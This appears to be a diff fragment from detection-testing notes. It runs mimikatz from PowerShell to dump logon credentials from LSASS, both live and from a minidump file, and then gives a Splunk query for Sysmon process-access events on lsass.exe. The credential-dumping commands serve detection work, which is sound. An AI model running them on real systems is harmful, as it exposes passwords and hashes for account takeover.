@@ -8,6 +8,9 @@ Unblock-File "C:\Temp\mk\x64\mimikatz.exe"
 (Get-Date).ToUniversalTime().ToString('o')
 & "C:\Temp\mk\x64\mimikatz.exe" "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "exit"
 
+(Get-Date).ToUniversalTime().ToString('o')
+& "C:\Temp\mk\x64\mimikatz.exe" "sekurlsa::minidump C:\Temp\lsass_benign2.dmp" "sekurlsa::logonpasswords full" "exit"
+
 index=windows host=winendpoint source="WinEventLog:Microsoft-Windows-Sysmon/Operational" "<EventID>10</EventID>" "lsass.exe"
 | rex field=_raw "<EventRecordID>(?<EventRecordID>\d+)"
 | rex field=_raw "Name='SourceImage'>(?<SourceImage>[^<]+)"
